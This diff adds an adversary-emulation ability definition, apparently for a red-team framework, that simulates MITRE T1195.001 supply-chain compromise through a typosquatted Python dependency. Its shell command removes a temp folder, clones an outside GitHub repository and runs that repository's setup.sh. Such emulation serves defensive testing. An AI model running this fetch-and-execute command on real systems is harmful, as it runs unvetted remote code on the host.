@@ -1,0 +1,14 @@
+id: req-t1195-001
+name: T1195.001 Software Dependencies Setup
+description: Simulates a Python requirements file that has been tampered with to include a typosquatted malicious library.
+tactic: initial-access
+technique_id: T1195.001
+technique_name: Supply Chain Compromise
+sub_technique: Software Dependencies
+tag: mitre
+executors:
+- name: sh
+  platform: linux
+  command: rm -rf /tmp/IA_Repo; git clone https://github.com/hacktifytechnologies/Initial-Access.git /tmp/IA_Repo; chmod +x /tmp/IA_Repo/T1195.001-Software_Dependencies/setup.sh; /tmp/IA_Repo/T1195.001-Software_Dependencies/setup.sh
+  payloads: []
+  parsers: []
